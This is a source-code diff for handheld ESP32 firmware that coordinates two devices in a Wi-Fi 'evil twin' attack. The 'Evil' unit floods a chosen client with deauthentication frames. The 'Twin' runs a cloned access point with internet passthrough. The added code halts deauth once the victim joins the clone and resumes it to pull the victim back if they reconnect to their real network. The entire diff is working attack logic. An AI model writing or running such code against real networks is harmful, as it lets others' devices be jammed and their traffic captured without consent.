@@ -111,6 +111,8 @@ typedef enum
     PP_MSG_TARGETING,     /* Evil -> Twin: now pushing this client            */
     PP_MSG_RENUDGE,       /* Twin -> Evil: client drifted back, nudge it      */
     PP_MSG_HEARTBEAT,     /* liveness                                         */
+    PP_MSG_TARGET_CAUGHT, /* Twin -> Evil: target is on the clone, hold deauth*/
+    PP_MSG_TARGET_LEFT,   /* Twin -> Evil: target dropped off, resume deauth  */
 } pp_msg_type_t;
 
 typedef struct __attribute__((packed))
@@ -193,6 +195,14 @@ static uint32_t s_guard_mark_ms = 0U;
 static bool s_renudge_req = false;      /* Twin asked Evil to re-nudge a drift */
 static uint32_t s_deauth_pulses = 0U;
 
+/* Evil: once the Twin confirms the target is on the clone it tells us to hold
+ * the deauth (the frames were slowing the caught client's new uplink). If the
+ * target later leaves the clone the Twin tells us to resume, to pull it back.
+ * Both signals are re-sent on the Twin's heartbeat, so a single lost packet in
+ * the (now quieter) air does not strand Evil in the wrong state. */
+static bool s_evil_target_caught = false;
+static bool s_evil_resume_req = false;
+
 /* Twin. */
 static char s_twin_ssid[33] = {0};
 static bool s_twin_target_acquired = false;
@@ -207,6 +217,9 @@ static bool s_twin_have_client = false;
 static uint8_t s_twin_from_evil[6] = {0};
 static bool s_twin_from_evil_valid = false;
 static bool s_twin_got_target = false;
+/* Recomputed each poll: is the designated target currently on the clone? Drives
+ * the CAUGHT/LEFT signal to Evil and the "GOT TARGET"/"TARGET LEFT" line. */
+static bool s_twin_target_present = false;
 
 /* Twin uplink picker: choose a saved Wi-Fi profile as the STA uplink so the
  * clone can pass clients through (NAPT). No keyboard here - networks are saved
@@ -395,6 +408,17 @@ static void pp_link_rx_cb_(const esp_now_recv_info_t *info, const uint8_t *data,
         case PP_MSG_RENUDGE:
             /* Evil (guard): Twin says client drifted back; allow one nudge. */
             s_renudge_req = true;
+            break;
+        case PP_MSG_TARGET_CAUGHT:
+            /* Evil: target confirmed on the clone. Hold deauth so the caught
+             * client's new uplink is not jammed; the task loop drops to Guard. */
+            s_evil_target_caught = true;
+            s_evil_resume_req = false;
+            break;
+        case PP_MSG_TARGET_LEFT:
+            /* Evil: target left the clone. Resume deauth to pull it back. */
+            s_evil_target_caught = false;
+            s_evil_resume_req = true;
             break;
         case PP_MSG_HEARTBEAT:
         default:
@@ -647,6 +671,8 @@ static void pp_evil_start_targeted_(void)
     s_evil_running = true;
     s_guard = false;
     s_deauth_pulses = 0U;
+    s_evil_target_caught = false;
+    s_evil_resume_req = false;
 }
 
 static void pp_evil_stop_(void)
@@ -709,6 +735,24 @@ static void pp_twin_poll_clients_(void)
     {
         s_twin_have_client = false;
     }
+
+    /* Recompute whether the designated target (the client Evil is pushing) is
+     * currently on the clone. This is what tells Evil to hold or resume deauth,
+     * and flips the "GOT TARGET"/"TARGET LEFT" line, including when the client
+     * disconnects (e.g. the user reconnects to their real Wi-Fi). */
+    bool present = false;
+    if (s_twin_from_evil_valid)
+    {
+        for (size_t i = 0U; i < count; i++)
+        {
+            if (clients[i].online && pp_mac_eq_(clients[i].mac, s_twin_from_evil))
+            {
+                present = true;
+                break;
+            }
+        }
+    }
+    s_twin_target_present = present;
 }
 
 static esp_err_t pp_twin_start_(void)
@@ -876,18 +920,19 @@ static void pp_draw_twin_(void)
     poom_arduboy_set_cursor(0, 33);
     (void)poom_arduboy_print(line);
 
-    /* who is actually on the clone, and whether it is the hand-off target. */
-    if (s_twin_have_client)
+    /* who is actually on the clone, and whether it is the hand-off target.
+     * Once the target has been caught, track whether it is still here: it
+     * flips to "TARGET LEFT" when the client drops (e.g. reconnects to its
+     * real Wi-Fi), which is also what tells Evil to resume. */
+    if (s_twin_got_target)
     {
-        if (s_twin_got_target)
-        {
-            (void)snprintf(line, sizeof(line), "GOT TARGET");
-        }
-        else
-        {
-            pp_short_id_(id, sizeof(id), s_twin_client);
-            (void)snprintf(line, sizeof(line), "On %.14s", id);
-        }
+        (void)snprintf(line, sizeof(line),
+                       s_twin_target_present ? "GOT TARGET" : "TARGET LEFT");
+    }
+    else if (s_twin_have_client)
+    {
+        pp_short_id_(id, sizeof(id), s_twin_client);
+        (void)snprintf(line, sizeof(line), "On %.14s", id);
     }
     else
     {
@@ -1143,7 +1188,8 @@ static void pp_draw_evil_run_(void)
     {
         char id[20];
         poom_arduboy_set_cursor(0, 13);
-        (void)poom_arduboy_print(F("Guard: holding"));
+        (void)poom_arduboy_print(s_evil_target_caught ? F("Caught: deauth off")
+                                                      : F("Guard: holding"));
         /* which client we are holding (the hand-off target, Evil side) */
         pp_short_id_(id, sizeof(id), s_clients[s_client_sel]);
         (void)snprintf(line, sizeof(line), "Held %.15s", id);
@@ -1249,6 +1295,18 @@ static void pp_task_(void *arg)
                     pp_send_(PP_MSG_TARGETING, s_op_channel, s_clients[ti], NULL);
                 }
             }
+
+            /* Twin: once the designated target has joined, tell Evil whether it
+             * is still on the clone. CAUGHT -> Evil holds deauth (so the caught
+             * client's uplink isn't jammed); LEFT -> Evil resumes to pull it
+             * back. Re-sent every heartbeat so a single lost packet can't strand
+             * Evil in the wrong state. */
+            if (!still_pairing && s_role == PP_ROLE_TWIN && s_twin_got_target)
+            {
+                pp_send_(s_twin_target_present ? PP_MSG_TARGET_CAUGHT
+                                               : PP_MSG_TARGET_LEFT,
+                         s_op_channel, NULL, NULL);
+            }
         }
 
         if (s_role == PP_ROLE_TWIN && s_screen == PP_SCREEN_TWIN_STATUS)
@@ -1288,9 +1346,10 @@ static void pp_task_(void *arg)
             s_deauth_pulses = poom_wifi_attacks_deauth_client_is_running()
                                   ? (s_deauth_pulses + 1U) : s_deauth_pulses;
 
-            /* If Twin confirmed our current client joined -> guard. */
-            if (s_evil_running && !s_sweep_mode &&
-                pp_is_caught_(s_clients[s_client_sel]))
+            /* Twin confirmed the target is on the clone -> stop deauth, guard.
+             * Driven by the re-sent CAUGHT signal (not the permanent caught
+             * set) so a later LEFT can resume the same client. */
+            if (s_evil_running && !s_sweep_mode && s_evil_target_caught)
             {
                 pp_evil_stop_();
                 s_guard = true;
@@ -1335,9 +1394,27 @@ static void pp_task_(void *arg)
         }
         else if (s_role == PP_ROLE_EVIL && s_screen == PP_SCREEN_EVIL_GUARD)
         {
+            if (s_evil_resume_req && !s_sweep_mode)
+            {
+                /* Twin says the target left the clone (e.g. reconnected to its
+                 * real Wi-Fi): resume deauth on the same client to pull it back.
+                 * s_evil_target_caught is already clear, so EVIL_RUN won't
+                 * immediately bounce us back here. */
+                s_evil_resume_req = false;
+                if (s_target_ap_valid && (s_client_count > 0U) &&
+                    (s_client_sel < s_client_count))
+                {
+                    poom_wifi_attacks_deauth_client_start(&s_target_ap,
+                                                          s_clients[s_client_sel]);
+                    s_evil_running = true;
+                    s_guard = false;
+                    s_screen = PP_SCREEN_EVIL_RUN;
+                    s_deauth_pulses = 0U;
+                }
+            }
             /* Guard: if Twin reported a drift, nudge the client once, rate
              * limited so a flapping client can't turn this back into a flood. */
-            if (s_renudge_req && (now - s_guard_mark_ms > PP_GUARD_RENUDGE_MS))
+            else if (s_renudge_req && (now - s_guard_mark_ms > PP_GUARD_RENUDGE_MS))
             {
                 if (s_target_ap_valid && s_client_count > 0U)
                 {
@@ -1604,10 +1681,10 @@ void menu_poom_party_init(void)
     s_caught_count = 0U;
     s_sweep_mode = false; s_sweep_cycle = 0U; s_sweep_idx = 0U;
     s_evil_running = false; s_guard = false; s_deauth_pulses = 0U;
-    s_renudge_req = false;
+    s_renudge_req = false; s_evil_target_caught = false; s_evil_resume_req = false;
     s_twin_ssid[0] = '\0'; s_twin_target_acquired = false;
     s_twin_have_client = false; s_passthrough = false; s_passthrough_tried = false;
-    s_twin_from_evil_valid = false; s_twin_got_target = false;
+    s_twin_from_evil_valid = false; s_twin_got_target = false; s_twin_target_present = false;
     memset(s_twin_from_evil, 0, sizeof(s_twin_from_evil));
     s_uplink_count = 0U; s_uplink_sel = 0U; s_uplink_scroll = 0U;
     s_uplink_connecting = false; s_uplink_mark_ms = 0U; s_uplink_ssid[0] = '\0';
